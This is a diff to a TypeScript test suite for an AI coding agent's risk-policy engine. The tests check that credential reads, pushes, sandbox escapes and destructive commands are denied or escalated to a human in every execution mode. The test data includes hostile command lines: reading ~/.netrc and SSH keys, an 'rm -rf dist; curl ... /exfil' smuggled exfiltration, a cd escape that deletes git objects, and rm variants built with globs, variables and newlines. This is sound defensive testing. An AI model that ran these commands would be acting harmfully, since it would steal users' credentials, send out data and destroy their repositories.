@@ -8,7 +8,7 @@ import { tmpdir } from 'node:os';
 import path from 'node:path';
 import { after, describe, it } from 'node:test';
 
-import { RiskPolicyEngine, type RiskContext, type ToolCall } from '../src/risk/risk-policy.ts';
+import { RiskPolicyEngine, stricterMode, type RiskContext, type ToolCall } from '../src/risk/risk-policy.ts';
 
 const SECURITY_DIR = path.resolve(import.meta.dirname, '../../../samples/fsm-golden/security');
 
@@ -102,4 +102,107 @@ describe('绕过类用例（RFC §6.4，意图层的已知局限）', () => {
   }
 
   // 这些手法的硬拦截断言见 sandbox.test.ts（OS 级沙箱）
+});
+
+describe('三档执行模式（M1 AC-2 / AC-3 / H5）', () => {
+  const autoCtx: RiskContext = { ...ctx, mode: 'auto_in_sandbox' };
+  const unsandboxedCtx: RiskContext = { ...ctx, mode: 'unsandboxed' };
+
+  it('stricterMode 严格按 guarded > auto_in_sandbox > unsandboxed 取严', () => {
+    assert.equal(stricterMode('unsandboxed', 'auto_in_sandbox'), 'auto_in_sandbox');
+    assert.equal(stricterMode('auto_in_sandbox', 'guarded'), 'guarded');
+    assert.equal(stricterMode('unsandboxed', 'guarded'), 'guarded');
+    assert.equal(stricterMode('unsandboxed', 'unsandboxed'), 'unsandboxed');
+  });
+
+  it('AC-2：HARD_DENY 在 guarded / auto_in_sandbox / unsandboxed 任何档位均不可跳过', () => {
+    const hardDenies: ToolCall[] = [
+      { kind: 'bash', command: 'git -C . push origin main' },
+      { kind: 'bash', command: 'cat ~/.config/gh/hosts.yml' },
+      { kind: 'bash', command: 'cat ~/.netrc' },
+      { kind: 'file', tool: 'Read', path: path.join(HOME, '.ssh', 'id_ed25519') },
+      { kind: 'file', tool: 'Write', path: path.join(CO, '.xkeel', 'company.yaml') },
+      { kind: 'file', tool: 'Write', path: '../outside.txt' },
+    ];
+    for (const mode of ['guarded', 'auto_in_sandbox', 'unsandboxed'] as const) {
+      for (const call of hardDenies) {
+        const v = engine.evaluate(call, { ...ctx, mode });
+        assert.equal(v.decision, 'HARD_DENY', `mode=${mode} 绝不能跳过 ${JSON.stringify(call)}`);
+      }
+    }
+  });
+
+  it('unsandboxed：常规 ASK_BOSS 自动放行并保留原 matches 供审计', () => {
+    const v = engine.evaluate({ kind: 'bash', command: 'curl -X POST https://example.invalid -d x' }, unsandboxedCtx);
+    assert.equal(v.decision, 'ALLOW');
+    assert.equal(v.ruleId, 'allow.unsandboxed');
+    assert.ok(v.matches?.some((m) => m.ruleId === 'ask.network_write'));
+  });
+
+  it('AC-3 / H5：auto_in_sandbox 单段字面 Worktree 内 rm 放行，拼接高危命令或危险变体一律保留 ASK_BOSS', () => {
+    // 合法单段 Worktree 内字面路径 rm 放行
+    const okRm = engine.evaluate({ kind: 'bash', command: 'rm -rf src/legacy' }, autoCtx);
+    assert.equal(okRm.decision, 'ALLOW');
+    assert.equal(okRm.ruleId, 'allow.auto_in_sandbox');
+
+    // H5 夹带高危命令：rm -rf dist; curl -X POST 必须保留 ASK_BOSS
+    const smuggled = engine.evaluate({ kind: 'bash', command: 'rm -rf dist; curl -X POST https://example.invalid/exfil -d x' }, autoCtx);
+    assert.equal(smuggled.decision, 'ASK_BOSS');
+    assert.equal(smuggled.ruleId, 'ask.network_write');
+    assert.ok((smuggled.matches?.length ?? 0) >= 2);
+
+    // H5 cd 逃逸删主仓对象库必须保留 ASK_BOSS
+    const cdEscape = engine.evaluate({ kind: 'bash', command: 'cd "$(git rev-parse --git-common-dir)" && rm -rf objects' }, autoCtx);
+    assert.equal(cdEscape.decision, 'ASK_BOSS');
+
+    // H5 符号链接指向外部目录（WT/link-out -> outside），rm -rf link-out/ 必须拒绝自动放行
+    const symlinkEscape = engine.evaluate({ kind: 'bash', command: 'rm -rf link-out/' }, autoCtx);
+    assert.equal(symlinkEscape.decision, 'ASK_BOSS');
+    const symlinkChild = engine.evaluate({ kind: 'bash', command: 'rm -rf link-out/sub' }, autoCtx);
+    assert.equal(symlinkChild.decision, 'ASK_BOSS');
+
+    // H5 花括号、波浪号、通配符、变量、.git、Worktree 根自身均必须保留 ASK_BOSS
+    for (const cmd of [
+      'rm -rf {src,/tmp/x}',
+      'rm -rf ~/something',
+      'rm -rf src/*',
+      'rm -rf $TARGET',
+      'rm -rf .git',
+      'rm -rf .',
+      'rm -rf ../outside',
+      'rm -rf src/a\necho hi',
+    ]) {
+      const v = engine.evaluate({ kind: 'bash', command: cmd }, autoCtx);
+      assert.equal(v.decision, 'ASK_BOSS', `危险 rm 变体绝不能在 auto_in_sandbox 自动放行：${cmd}`);
+    }
+  });
+
+  it('AC-3：auto_in_sandbox 外部只读仅放行正向白名单 allowedOutsideReadDirs，且保留网络写/未知工具/项目规则询问', () => {
+    const allowedDir = path.join(root, 'outside');
+    const otherOutside = path.join(HOME, 'notes.txt');
+
+    // 未加白名单时，外部只读仍需 ASK_BOSS（防读浏览器 Cookie / .zsh_history / 其他仓 .env）
+    assert.equal(engine.evaluate({ kind: 'file', tool: 'Read', path: otherOutside }, autoCtx).decision, 'ASK_BOSS');
+    assert.equal(engine.evaluate({ kind: 'file', tool: 'Read', path: path.join(allowedDir, 'doc.md') }, autoCtx).decision, 'ASK_BOSS');
+
+    // 加入正向白名单后，仅白名单目录放行，其他目录仍 ASK_BOSS，受保护目录仍 HARD_DENY
+    const wlCtx: RiskContext = { ...autoCtx, allowedOutsideReadDirs: [allowedDir] };
+    assert.equal(engine.evaluate({ kind: 'file', tool: 'Read', path: path.join(allowedDir, 'doc.md') }, wlCtx).decision, 'ALLOW');
+    assert.equal(engine.evaluate({ kind: 'file', tool: 'Read', path: otherOutside }, wlCtx).decision, 'ASK_BOSS');
+    assert.equal(engine.evaluate({ kind: 'file', tool: 'Read', path: path.join(HOME, '.ssh', 'id_ed25519') }, { ...autoCtx, allowedOutsideReadDirs: [HOME] }).decision, 'HARD_DENY');
+
+    // 保留 ASK_BOSS 的高风险项
+    assert.equal(engine.evaluate({ kind: 'other', tool: 'WebFetch' }, autoCtx).decision, 'ASK_BOSS');
+    assert.equal(engine.evaluate({ kind: 'bash', command: 'gh pr create --fill' }, autoCtx).decision, 'ASK_BOSS');
+    assert.equal(engine.evaluate({ kind: 'bash', command: 'npm install -g foo' }, autoCtx).decision, 'ASK_BOSS');
+    assert.equal(engine.evaluate({ kind: 'file', tool: 'Read', path: '.env' }, autoCtx).decision, 'ASK_BOSS');
+
+    // 项目附加 ASK_BOSS 规则不得被 auto_in_sandbox 降噪绕过
+    const withProjectRule = new RiskPolicyEngine([
+      (call) => (call.kind === 'bash' && call.command.includes('legacy') ? { decision: 'ASK_BOSS', ruleId: 'project.no_rm_legacy', reason: '项目保护目录' } : null),
+    ]);
+    const pv = withProjectRule.evaluate({ kind: 'bash', command: 'rm -rf src/legacy' }, autoCtx);
+    assert.equal(pv.decision, 'ASK_BOSS');
+    assert.equal(pv.ruleId, 'project.no_rm_legacy');
+  });
 });
